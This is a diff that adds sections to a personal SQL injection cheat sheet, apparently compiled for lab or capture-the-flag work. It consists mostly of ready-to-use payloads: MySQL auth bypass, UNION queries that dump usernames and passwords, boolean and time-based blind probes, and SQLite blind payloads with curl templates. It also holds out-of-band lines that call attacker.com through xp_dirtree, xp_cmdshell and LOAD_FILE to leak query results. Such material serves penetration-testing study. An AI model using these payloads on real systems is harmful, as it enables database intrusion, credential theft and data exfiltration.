@@ -63,6 +63,50 @@ These are my exact customized payloads used to successfully exploit the live lab
     '||dbms_pipe.receive_message('a',10)--
     ```
 
+### 🔎 5. MySQL Auth Bypass, UNION & Blind `LIKE` Payloads
+*   **Authentication Bypass:**
+    ```sql
+    ' OR 1=1;--
+    ```
+*   **In-Band UNION Enumeration (`id=0` hides original row):**
+    ```sql
+    0 UNION SELECT 1,2,database()
+    0 UNION SELECT 1,2,group_concat(table_name) FROM information_schema.tables WHERE table_schema = 'db_name'
+    0 UNION SELECT 1,2,group_concat(column_name) FROM information_schema.columns WHERE table_name = 'users'
+    0 UNION SELECT 1,2,group_concat(username,':',password SEPARATOR '<br>') FROM users
+    ```
+*   **Boolean-Based Blind (`LIKE` wildcard probing):**
+    ```sql
+    admin123' UNION SELECT 1,2,3 WHERE database() LIKE '%';--
+    admin123' UNION SELECT 1,2,3 WHERE database() LIKE 's%';--
+    admin123' UNION SELECT 1,2,3 FROM information_schema.tables WHERE table_schema = 'db_name' AND table_name LIKE 'u%';--
+    admin123' UNION SELECT 1,2,3 FROM users WHERE username='admin' AND password LIKE '3%';--
+    ```
+*   **Time-Based Blind (`UNION SELECT SLEEP`):**
+    ```sql
+    admin123' UNION SELECT SLEEP(5),2;--
+    admin123' UNION SELECT SLEEP(5),2 WHERE database() LIKE 's%';--
+    admin123' UNION SELECT SLEEP(5),2 FROM information_schema.tables WHERE table_schema = 'db_name' AND table_name LIKE 'u%';--
+    admin123' UNION SELECT SLEEP(3),2 FROM users WHERE username='admin' AND password LIKE '4%';--
+    ```
+
+### 🗃️ 6. SQLite Blind SQLi (`ORDER BY` + `CASE WHEN`)
+*   **Boolean Conditions:**
+    ```sql
+    CASE WHEN 1=1 THEN title ELSE done END
+    CASE WHEN 1=2 THEN title ELSE done END
+    CASE WHEN sqlite_version() IS NOT NULL THEN title ELSE done END
+    CASE WHEN (SELECT length(flag) FROM flag LIMIT 1)=38 THEN title ELSE done END
+    CASE WHEN (SELECT substr(flag,1,1) FROM flag LIMIT 1)='f' THEN title ELSE done END
+    ```
+*   **cURL Templates:**
+    ```bash
+    curl -sG 'http://TARGET/' \
+      --data-urlencode "order=CASE WHEN (SELECT length(flag) FROM flag LIMIT 1)=38 THEN title ELSE done END"
+    curl -sG 'http://TARGET/' \
+      --data-urlencode "order=CASE WHEN (SELECT substr(flag,1,1) FROM flag LIMIT 1)='f' THEN title ELSE done END"
+    ```
+
 ---
 
 ## 🔍 General SQLi Reference Tables
@@ -243,6 +287,9 @@ Forcing the database to resolve an external DNS address using Burp Collaborator 
 *   **Microsoft (SQL Server):**
     ```sql
     exec master..xp_dirtree '//BURP-COLLABORATOR-SUBDOMAIN/a'
+    EXEC master..xp_dirtree '\\attacker.com\share';
+    -- Only if xp_cmdshell is enabled (disabled by default in modern MSSQL)
+    EXEC xp_cmdshell 'nslookup data.attacker.com';
     ```
 *   **PostgreSQL:**
     ```sql
@@ -282,5 +329,36 @@ Stealing query results directly inside the resolved subdomain of an out-of-band 
     ```
 *   **MySQL (Windows Only):**
     ```sql
+    SELECT LOAD_FILE(CONCAT('\\\\', (SELECT database()), '.attacker.com\\share'));
     SELECT YOUR-QUERY-HERE INTO OUTFILE '\\\\BURP-COLLABORATOR-SUBDOMAIN\a'
     ```
+
+---
+
+### 🗃️ 13. SQLite Quick Reference
+
+| Task | SQLite Syntax |
+| :--- | :--- |
+| **Version** | `SELECT sqlite_version();` |
+| **Tables** | `SELECT name FROM sqlite_master WHERE type='table';` |
+| **Table Count** | `SELECT COUNT(*) FROM sqlite_master WHERE type='table';` |
+| **Row-by-Row Table** | `SELECT name FROM sqlite_master WHERE type='table' LIMIT 1 OFFSET 0;` |
+| **Schema (CREATE)** | `SELECT sql FROM sqlite_master WHERE type='table' AND name='TABLE_NAME';` |
+| **Columns** | `PRAGMA table_info('TABLE_NAME');` / `SELECT name FROM pragma_table_info('TABLE_NAME');` |
+| **String Length** | `length(col)` |
+| **Substring** | `substr(col, start, len)` |
+| **Conditional** | `CASE WHEN cond THEN expr1 ELSE expr2 END` |
+
+---
+
+### 🧭 14. Blind & OOB Technique Selector + Listeners
+
+| Scenario | Technique |
+| :--- | :--- |
+| Output or errors visible in response | In-Band (UNION / Error-Based) |
+| Different content/boolean signal for true vs false | Boolean-Based Blind |
+| Identical response regardless of condition | Time-Based Blind (use 5–10s sleep; verify twice) |
+| Time-based blocked or too noisy (outbound DNS/HTTP allowed) | Out-of-Band (OOB) |
+
+*   **OOB Listeners:** Burp Collaborator, [Interactsh](https://github.com/projectdiscovery/interactsh) (free/self-hosted), or custom Python DNS (`dnslib`) / HTTP listener.
+*   **DNS Constraint:** Each subdomain label is limited to **63 characters**, and target DB server must allow outbound traffic.
